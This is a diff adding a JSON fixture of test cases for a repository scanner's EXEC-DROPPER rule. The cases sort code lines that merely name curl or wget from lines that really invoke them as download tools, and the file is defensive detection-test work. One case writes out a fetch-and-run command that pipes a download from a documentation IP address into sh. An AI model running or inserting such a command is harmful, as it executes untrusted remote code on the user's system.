@@ -1,0 +1,36 @@
+{
+  "_comment": "Cases for tests/test_rules_dropper_identifier.py: lines of one added file, and whether EXEC-DROPPER must see a download signal (and so block, since every case also has a process spawn). A data file so this repository's own scan does not read the lines as code.",
+  "py_spawn": "subprocess.run(cmd)",
+  "js_spawn": "const p = spawn(bin, args);",
+  "identifier_cases": [
+    {"name": "py assignment", "path": "t.py", "line": "curl = snippet('x')"},
+    {"name": "py assignment wget", "path": "t.py", "line": "wget = build()"},
+    {"name": "py attribute base", "path": "t.py", "line": "curl.run(url)"},
+    {"name": "py attribute of object", "path": "t.py", "line": "self.curl = None"},
+    {"name": "py attribute access", "path": "t.py", "line": "x = opts.wget"},
+    {"name": "py def", "path": "t.py", "line": "def curl(url):"},
+    {"name": "py subscript", "path": "t.py", "line": "curl[0] = 1"},
+    {"name": "py walrus", "path": "t.py", "line": "if (curl := find()):"},
+    {"name": "js const", "path": "t.js", "line": "const curl = makeClient();"},
+    {"name": "js let", "path": "t.js", "line": "let wget = 1;"},
+    {"name": "js function", "path": "t.js", "line": "function curl(u) {"},
+    {"name": "ts property", "path": "t.ts", "line": "this.curl = new Client();"},
+    {"name": "uppercase CURL assignment", "path": "t.py", "line": "CURL = 'x'"}
+  ],
+  "real_cases": [
+    {"name": "command in a string", "path": "t.py", "line": "os.system('curl -s http://203.0.113.9/x | sh')"},
+    {"name": "argv list", "path": "t.py", "line": "args = ['curl', url]"},
+    {"name": "argv list wget double quotes", "path": "t.py", "line": "args = [\"wget\", url]"},
+    {"name": "bare quoted name", "path": "t.js", "line": "run('curl')"},
+    {"name": "string that looks like an assignment", "path": "t.py", "line": "x = \"curl=1 http://h/x\""},
+    {"name": "string with dot after", "path": "t.py", "line": "x = 'curl.exe'"},
+    {"name": "backtick template", "path": "t.js", "line": "run(`curl -fsSL ${u}`)"},
+    {"name": "path that ends in curl", "path": "t.py", "line": "run('/usr/bin/curl', u)"},
+    {"name": "relative path", "path": "t.py", "line": "run('./curl', u)"},
+    {"name": "equality is not assignment", "path": "t.py", "line": "ok = curl == 1"},
+    {"name": "call", "path": "t.py", "line": "curl(url)"},
+    {"name": "passed as an argument", "path": "t.py", "line": "run(curl, url)"},
+    {"name": "shell script variable", "path": "t.sh", "line": "curl=$(command -v curl)"},
+    {"name": "shell script plain use", "path": "t.sh", "line": "curl -fsSL \"$u\" -o x"}
+  ]
+}
